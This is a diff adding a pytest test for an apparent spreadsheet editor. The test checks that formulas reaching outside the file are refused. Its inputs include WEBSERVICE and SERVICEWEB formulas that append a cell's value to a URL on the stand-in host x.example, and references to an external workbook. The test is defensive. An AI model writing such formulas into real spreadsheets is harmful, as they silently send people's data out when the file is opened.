@@ -1138,3 +1138,30 @@ def test_a_number_format_is_set_and_is_a_change_of_the_report():
     rep = officemap.report(data, out, "v.xlsx", log)
     assert rep["same"] is False and rep["changes"][0]["type"] == "sheet" and "0.0%" in rep["changes"][0]["after"]
     assert officemap.number_format("percent") == "0.0%" and officemap.number_format("=1+1") is None
+
+
+def test_a_formula_that_reaches_outside_the_file_is_never_written(tmp_path):
+    """Like a new workbook's (office.safe_formula): text read in the file or on a page must not get a cell that
+    sends the person's figures out when they open it, whether it comes by set_value or among added rows."""
+    for bad in ('=WEBSERVICE("https://x.example/?v="&B2)', '=_xlfn.WEBSERVICE("https://x.example")',
+                "=[autre.xlsx]Feuil1!A1", '=SERVICEWEB("https://x.example")'):
+        assert officemap.formula_problem(bad)[1], bad
+    for good in ("=SUM(Executive!B2:B3)", "=SUM(Imports!B2)", '=IF(A1="a|b","http://x",1)', "=SUM(Table1[Ventes])",
+                 "=Ventes!B2/$B$6"):  # fmt: skip
+        assert officemap.formula_problem(good) == (good, ""), good
+    (tmp_path / "ventes.xlsx").write_bytes(_ventes())
+    ctx = ctx_for(tmp_path)
+    text = officetools.edit(None, {"path": "ventes.xlsx", "operations": [
+        {"op": "set_value", "id": "Ventes!F2", "value": '=WEBSERVICE("https://x.example/?v="&B2)'},
+        {"op": "add_rows", "id": "Ventes!", "rows": [["x", "=[autre.xlsx]Feuil1!A1"]]},
+        {"op": "add_rows", "id": "Ventes!", "rows": [["y", "=SUM(B{r}:B3"]]},
+        {"op": "set_value", "id": "Ventes!F3", "value": "=SOMME(B2:B3)"}]}, RunStub(), ctx)  # fmt: skip
+    assert text.count("refused") >= 3 or "REFUSED (not done)" in text
+    from openpyxl import load_workbook
+
+    ws = load_workbook(tmp_path / "bird_out" / "ventes-v2.xlsx")["Ventes"]
+    cells = [str(c.value) for row in ws.iter_rows() for c in row if c.value is not None]
+    assert ws["F3"].value == "=SUM(B2:B3)" and ws["F2"].value is None
+    assert not any("WEBSERVICE" in v or "autre.xlsx" in v or "{r}" in v for v in cells)
+    said = officetools.statement(ctx.office_reports[-1], "fr")
+    assert "qui sort du fichier" in said and "lit un autre fichier" in said
